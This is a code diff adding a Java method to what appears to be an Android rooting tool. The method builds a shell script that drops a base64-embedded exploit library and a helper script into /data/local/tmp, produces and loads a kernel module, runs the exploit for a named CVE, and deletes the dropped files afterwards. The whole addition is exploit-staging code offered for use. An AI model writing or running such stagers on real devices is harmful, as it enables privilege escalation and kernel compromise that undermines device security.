@@ -196,4 +196,65 @@ public final class GuideScripts {
                 // 标志由外层子 shell 补（带 SO_RC），脚本自己只把退出码带出去
                 "exit $SO_RC\n";
     }
+
+    public static String getCve2026_145930(File ghostSo, String script) {
+        byte[] ghostBytes;
+        try {
+            // adb shell 读不到 nativeLibraryDir，只能由 App 自己读出来再随脚本下发
+            ghostBytes = FileUtils.readFileBytes(ghostSo);
+        } catch (Exception e) {
+            return "";
+        }
+
+        final String shPath = "/data/local/tmp/skroot_cve14593.sh";
+        final String soPath = "/data/local/tmp/skroot_cve14593.so";
+        final String koPath = "/data/local/tmp/skroot_cve14593.sh.ko";
+        final String heredocTag = "__SKROOT_14593_PAYLOAD_EOF__";
+        final String soHeredocTag = "__SKROOT_14593_SO_EOF__";
+        String scriptText = script.endsWith("\n") ? script : script + "\n";
+        String soBase64 = FileUtils.toBase64Lines(ghostBytes, 76);
+
+        return "#!/system/bin/sh\n" +
+                "SH_PATH=\"" + shPath + "\"\n" +
+                "SO_PATH=\"" + soPath + "\"\n" +
+                "KO_PATH=\"" + koPath + "\"\n" +
+                "\n" +
+                "echo \"[+] Releasing script to $SH_PATH ...\"\n" +
+                "rm -f \"$SH_PATH\" \"$SH_PATH.ko\" 2>/dev/null\n" +
+                "cat > \"$SH_PATH\" << '" + heredocTag + "'\n" +
+                scriptText +
+                heredocTag + "\n" +
+                "if [ ! -s \"$SH_PATH\" ]; then\n" +
+                "    echo \"[!] Failed to release script: $SH_PATH\"\n" +
+                "    exit 1\n" +
+                "fi\n" +
+                "chmod 755 \"$SH_PATH\"\n" +
+                "\n" +
+                "echo \"[+] Releasing exploit to $SO_PATH ...\"\n" +
+                "rm -f \"$SO_PATH\" 2>/dev/null\n" +
+                "base64 -d > \"$SO_PATH\" << '" + soHeredocTag + "'\n" +
+                soBase64 +
+                soHeredocTag + "\n" +
+                "if [ \"$(stat -c '%s' \"$SO_PATH\" 2>/dev/null)\" != \"" + ghostBytes.length + "\" ]; then\n" +
+                "    echo \"[!] Failed to release exploit: $SO_PATH\"\n" +
+                "    exit 1\n" +
+                "fi\n" +
+                "chmod 755 \"$SO_PATH\"\n" +
+                "\n" +
+                "echo \"[+] Releasing ko by running $SH_PATH ...\"\n" +
+                "rm -f \"$KO_PATH\" 2>/dev/null\n" +
+                "\"$SH_PATH\" < /dev/null\n" +
+                "rm -f \"$SH_PATH\" 2>/dev/null\n" +
+                "if [ ! -s \"$KO_PATH\" ]; then\n" +
+                "    echo \"[!] Failed to release ko: $KO_PATH\"\n" +
+                "    exit 1\n" +
+                "fi\n" +
+                "\n" +
+                // stdin 要显式指到 /dev/null：shell 常驻后 stdin 不再关闭，否则子进程读 stdin 会一直卡住
+                "\"$SO_PATH\" \"$KO_PATH\" < /dev/null\n" +
+                "SO_RC=$?\n" +
+                "rm -f \"$SO_PATH\" 2>/dev/null\n" +
+                // 标志由外层子 shell 补（带 SO_RC），脚本自己只把退出码带出去
+                "exit $SO_RC\n";
+    }
 }
